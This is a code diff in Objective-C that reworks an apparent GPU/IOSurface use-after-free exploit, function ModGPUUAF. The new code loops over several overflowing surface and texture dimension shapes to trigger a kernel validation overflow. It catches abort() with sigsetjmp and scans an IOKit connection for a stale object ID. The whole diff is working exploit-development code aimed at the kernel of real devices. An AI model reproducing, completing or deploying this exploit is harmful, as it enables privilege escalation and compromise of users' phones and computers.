@@ -3722,43 +3722,72 @@ NSString *ModGPUUAF(void) {
         continue;
     }
 
-    // plant the UAF: 1 x 65535 IOSurface + overflow texture descriptor
+    // plant the UAF: 1 x 65535 IOSurface + overflow texture descriptor.
+    // The baseline is now exactly the documented one (0 of 128), so the oracle
+    // is on the right connection - what is missing is the trigger.  The result
+    // of every attempt is printed, and several dimension shapes are tried,
+    // because the overflow that reaches the kernel's ADDS check depends on how
+    // (height<<16)|width packs.
     uint32_t stale = 0;
-    NSDictionary *props = @{
-        (id)kIOSurfaceWidth:           @(1),
-        (id)kIOSurfaceHeight:          @(0xFFFF),
-        (id)kIOSurfaceBytesPerElement: @(4),
-        (id)kIOSurfacePixelFormat:     @(0x42475241),
+    struct { uint32_t w, h; const char *lbl; } shapes[] = {
+        {1, 0xFFFF, "1 x 65535"},
+        {0xFFFF, 1, "65535 x 1"},
+        {0xFFFF, 0xFFFF, "65535 x 65535"},
+        {0x10000, 1, "65536 x 1"},
+        {1, 0x10000, "1 x 65536"},
     };
-    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
-    if (!surf) {
-        [out appendString:@"IOSurfaceCreate(1x65535) failed\n"];
-        continue;
-    }
-    jpegUAFFlog([NSString stringWithFormat:
-                @"[uaf] surface %lux%lu",
-                (unsigned long)IOSurfaceGetWidth(surf),
-                (unsigned long)IOSurfaceGetHeight(surf)]);
+    for (int si = 0; si < 5 && !stale; si++) {
+        NSDictionary *props = @{
+            (id)kIOSurfaceWidth:           @(shapes[si].w),
+            (id)kIOSurfaceHeight:          @(shapes[si].h),
+            (id)kIOSurfaceBytesPerElement: @(4),
+            (id)kIOSurfacePixelFormat:     @(0x42475241),
+        };
+        IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        if (!surf) {
+            [out appendFormat:@"  %s: IOSurfaceCreate failed\n", shapes[si].lbl];
+            continue;
+        }
+        [out appendFormat:@"  %s: surface %lux%lu\n", shapes[si].lbl,
+            (unsigned long)IOSurfaceGetWidth(surf),
+            (unsigned long)IOSurfaceGetHeight(surf)];
 
-    MTLTextureDescriptor *desc = [MTLTextureDescriptor new];
-    desc.textureType      = MTLTextureType2D;
-    desc.pixelFormat      = MTLPixelFormatBGRA8Unorm;
-    desc.width            = 1;
-    desc.height           = 0xFFFF;
-    desc.mipmapLevelCount = 1;
-    desc.usage            = MTLTextureUsageShaderRead;
+        MTLTextureDescriptor *desc = [MTLTextureDescriptor new];
+        desc.textureType      = MTLTextureType2D;
+        desc.pixelFormat      = MTLPixelFormatBGRA8Unorm;
+        desc.width            = shapes[si].w;
+        desc.height           = shapes[si].h;
+        desc.mipmapLevelCount = 1;
+        desc.usage            = MTLTextureUsageShaderRead;
 
-    gpu_abort_armed = 1;
-    if (sigsetjmp(gpu_abort_jmp, 1) == 0) {
-        id<MTLTexture> tex = [dev newTextureWithDescriptor:desc
-                                                 iosurface:surf plane:0];
-        jpegUAFFlog([NSString stringWithFormat:
-                    @"[uaf] newTexture returned %@", tex]);
-    } else {
-        jpegUAFFlog(@"[uaf] escaped an abort() in the validation path");
+        gpu_abort_armed = 1;
+        if (sigsetjmp(gpu_abort_jmp, 1) == 0) {
+            id<MTLTexture> tex = [dev newTextureWithDescriptor:desc
+                                                     iosurface:surf plane:0];
+            [out appendFormat:@"  %s: newTexture -> %s\n", shapes[si].lbl,
+                tex ? "OK" : "nil"];
+            jpegUAFFlog([NSString stringWithFormat:@"[uaf] %s -> %@",
+                         shapes[si].lbl, tex]);
+        } else {
+            [out appendFormat:@"  %s: escaped abort()\n", shapes[si].lbl];
+            jpegUAFFlog([NSString stringWithFormat:@"[uaf] %s escaped abort",
+                         shapes[si].lbl]);
+        }
+        gpu_abort_armed = 0;
+        CFRelease(surf);
+
+        // scan for the stale ID
+        for (uint32_t id = 1; id <= 128; id++) {
+            kern_return_t kr = t2(conn, 3, id, 0);
+            if (kr != (kern_return_t)0xe00002c2) {
+                jpegUAFFlog([NSString stringWithFormat:
+                            @"[uaf] stale_id=%u kr=%#x", id, kr]);
+                [out appendFormat:@"  *** STALE ID %u -> kr=%#x ***\n", id, kr];
+                stale = id;
+                break;
+            }
+        }
     }
-    gpu_abort_armed = 0;
-    CFRelease(surf);
 
     // scan for the stale ID
     for (uint32_t id = 1; id <= 128; id++) {
